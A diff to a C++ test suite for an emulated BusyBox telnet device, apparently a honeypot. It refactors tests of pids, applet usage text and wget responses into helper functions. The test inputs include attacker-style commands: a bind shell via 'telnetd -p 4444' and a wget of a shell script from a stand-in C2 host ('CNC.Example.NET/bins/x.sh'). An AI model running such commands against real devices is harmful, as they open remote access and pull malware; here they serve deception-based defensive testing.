@@ -1001,6 +1001,34 @@ TEST(TelnetDevice, TheLoginReadsEtcProfile) {
                 shell.context().history.back().find("profile") == std::string::npos);
 }
 
+namespace {
+
+/// The pid ps shows for the process whose line holds `needle`.
+std::string pid_in_ps(Shell& shell, const std::string& needle) {
+    std::string pid;
+    for (const auto& line : lines_of(run(shell, "ps"))) {
+        if (line.find(needle) != std::string::npos) {
+            std::istringstream in(line);
+            in >> pid;
+        }
+    }
+    return pid;
+}
+
+/// The pids of twenty background jobs, as $! gives them. The interactive
+/// shell also prints each job as "[1] 21580", which is left out.
+std::vector<std::string> twenty_job_pids(Shell& shell) {
+    std::vector<std::string> pids;
+    for (const auto& line : lines_of(run(shell, "for i in $(seq 1 20); do true & echo $!; done"))) {
+        if (!line.starts_with("[")) {
+            pids.push_back(line);
+        }
+    }
+    return pids;
+}
+
+}  // namespace
+
 // M55: two sessions open at once are one kernel to an attacker who compares
 // them, so a pid one holds never appears in the other.
 TEST(TelnetDevice, TwoSessionsNeverShowTheSamePid) {
@@ -1008,23 +1036,11 @@ TEST(TelnetDevice, TwoSessionsNeverShowTheSamePid) {
     Shell second = make_session();
     const std::string second_shell = run(second, "echo $$");
     (void)run(second, "telnetd -p 4444");
-    std::string second_daemon;
-    for (const auto& line : lines_of(run(second, "ps"))) {
-        if (line.find("telnetd -p 4444") != std::string::npos) {
-            std::istringstream in(line);
-            in >> second_daemon;
-        }
-    }
+    const std::string second_daemon = pid_in_ps(second, "telnetd -p 4444");
     ASSERT_FALSE(second_daemon.empty());
     // Sessions that start together sit three pids apart: twenty jobs in the
     // first walk past the second's shell and daemon.
-    std::vector<std::string> first_pids;
-    for (const auto& line : lines_of(run(first, "for i in $(seq 1 20); do true & echo $!; done"))) {
-        // The interactive shell also prints each job as "[1] 21580".
-        if (!line.starts_with("[")) {
-            first_pids.push_back(line);
-        }
-    }
+    const std::vector<std::string> first_pids = twenty_job_pids(first);
     ASSERT_EQ(first_pids.size(), 20U);
     for (const auto& pid : first_pids) {
         EXPECT_NE(pid + "\n", second_shell);
@@ -1071,6 +1087,32 @@ TEST(TelnetDevice, TypeFindsTheProgramsAshHasNoBuiltinFor) {
     EXPECT_EQ(run(shell, "command -v /usr/bin/python3; echo $?"), "127\n");
 }
 
+namespace {
+
+/// What is wrong with an applet's answer to --help, or "" when nothing is:
+/// the 1.19.4 banner, its usage (egrep and fgrep were built without one),
+/// two closing newlines and status 1. test alone takes --help as an
+/// expression and prints nothing.
+std::string usage_fault(const std::string& applet, const Shell::Result& result) {
+    if (applet == "test") {
+        return result.output.empty() && result.status == 0 ? "" : "test printed or failed";
+    }
+    const std::string body = applet == "egrep" || applet == "fgrep" ? "\nNo help available.\n\n"
+                                                                    : "\nUsage: " + applet + " ";
+    if (!result.output.starts_with("BusyBox v1.19.4 ")) {
+        return "no 1.19.4 banner";
+    }
+    if (result.output.find(body) == std::string::npos) {
+        return "no usage";
+    }
+    if (!result.output.ends_with("\n\n")) {
+        return "no blank line at the end";
+    }
+    return result.status == 1 ? "" : "status is not 1";
+}
+
+}  // namespace
+
 // 02-P17: every applet the binary lists answers --help with its 1.19 usage
 // and status 1, as bb_show_usage does; test alone takes --help as an
 // expression, as POSIX asks.
@@ -1079,21 +1121,9 @@ TEST(TelnetDevice, EveryAppletShowsItsUsageForHelp) {
     const auto applets = lines_of(run(shell, "busybox --list"));
     ASSERT_GT(applets.size(), 70U);
     for (const auto& applet : applets) {
-        const auto result = shell.execute("busybox " + applet + " --help");
         // At the terminal both streams are one.
-        if (applet == "test") {
-            EXPECT_EQ(result.output, "") << applet;
-            EXPECT_EQ(result.status, 0) << applet;
-            continue;
-        }
-        EXPECT_TRUE(result.output.starts_with("BusyBox v1.19.4 ")) << applet;
-        // egrep and fgrep were built without a usage of their own.
-        const std::string body = applet == "egrep" || applet == "fgrep"
-                                     ? "\nNo help available.\n\n"
-                                     : "\nUsage: " + applet + " ";
-        EXPECT_NE(result.output.find(body), std::string::npos) << applet;
-        EXPECT_TRUE(result.output.ends_with("\n\n")) << applet;
-        EXPECT_EQ(result.status, 1) << applet;
+        const auto result = shell.execute("busybox " + applet + " --help");
+        EXPECT_EQ(usage_fault(applet, result), "") << applet << ":\n" << result.output;
     }
 }
 
@@ -1110,6 +1140,10 @@ TEST(TelnetDevice, BuiltinsRunAsAppletsAnswerAsTheApplet) {
     EXPECT_EQ(run(shell, "printf; echo $?"), "-sh: usage: printf FORMAT [ARGUMENT...]\n2\n");
     EXPECT_EQ(run(shell, "busybox kill 31999; echo $?"),
               "kill: can't kill pid 31999: No such process\n1\n");
+}
+
+TEST(TelnetDevice, AppletsParseTheirOwnOptions) {
+    auto shell = make_session();
     EXPECT_EQ(run(shell, "busybox pwd -x"), "/\n");
     EXPECT_EQ(run(shell, "busybox echo -x"), "-x\n");
     EXPECT_EQ(run(shell, "busybox [[ 1 = 1 ]]; echo $?; busybox [[ 1 = 1 ]; echo $?"),
@@ -1120,6 +1154,18 @@ TEST(TelnetDevice, BuiltinsRunAsAppletsAnswerAsTheApplet) {
     EXPECT_TRUE(run(shell, "lsattr -Z").starts_with("lsattr: invalid option -- 'Z'\nBusyBox"));
     EXPECT_TRUE(run(shell, "su -Z").starts_with("su: invalid option -- 'Z'\nBusyBox"));
 }
+
+namespace {
+
+/// Whether an address is a documentation, private or loopback one.
+bool reserved_address(const std::string& address) {
+    return std::ranges::any_of(
+        std::array<std::string_view, 6>{
+            "198.51.100.", "192.0.2.", "203.0.113.", "10.", "127.", "192.168."},
+        [&address](std::string_view prefix) { return address.starts_with(prefix); });
+}
+
+}  // namespace
 
 // 02-P18: wget's length and address come from the URL and the name, so the
 // same download looks the same in every session and two downloads differ.
@@ -1139,13 +1185,8 @@ TEST(TelnetDevice, WgetAnswersEachUrlTheSameWay) {
         << first;
     const std::string address = parts[1].str();
     const std::size_t length = std::stoul(parts[2].str());
-    EXPECT_GE(length, 700U);
-    EXPECT_LT(length, 3700U);
-    // Never a documentation, private or loopback address.
-    for (const char* reserved :
-         {"198.51.100.", "192.0.2.", "203.0.113.", "10.", "127.", "192.168."}) {
-        EXPECT_FALSE(address.starts_with(reserved)) << address;
-    }
+    EXPECT_TRUE(length >= 700U && length < 3700U) << length;
+    EXPECT_FALSE(reserved_address(address)) << address;
     // A name is case blind, as DNS is: the same address.
     EXPECT_NE(fetch("http://CNC.Example.NET/bins/x.sh").find("(" + address + ":80)"),
               std::string::npos);
